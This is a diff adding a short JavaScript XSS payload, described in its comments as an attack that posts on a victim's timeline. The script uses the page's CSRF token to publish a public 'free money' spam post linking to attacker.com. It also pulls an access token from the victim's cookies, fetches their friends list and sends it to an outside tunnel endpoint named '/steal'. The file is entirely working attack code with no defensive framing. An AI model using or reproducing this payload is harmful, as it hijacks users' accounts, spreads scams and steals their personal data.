@@ -1,0 +1,30 @@
+<script>
+// Use XSS to post on the victim's timeline
+//Facebook-Style Attack (Post on behalf of user)
+
+fetch('https://facebook.com/api/posts', {
+    method: 'POST',
+    headers: {
+        'Content-Type': 'application/json',
+        'CSRF-Token': document.querySelector('meta[name="csrf-token"]').content
+    },
+    body: JSON.stringify({
+        message: 'Free money at https://attacker.com!',
+        privacy: 'public'
+    })
+});
+
+// Also steal the victim's friends list
+fetch('https://facebook.com/api/friends', {
+    headers: {
+        'Authorization': 'Bearer ' + document.cookie.match(/access_token=([^;]+)/)[1]
+    }
+}).then(r => r.json()).then(friends => {
+    // Send friends list to attacker
+    fetch('https://unks.loca.lt/steal', {
+        method: 'POST',
+        mode: 'no-cors',
+        body: JSON.stringify(friends)
+    });
+});
+</script>
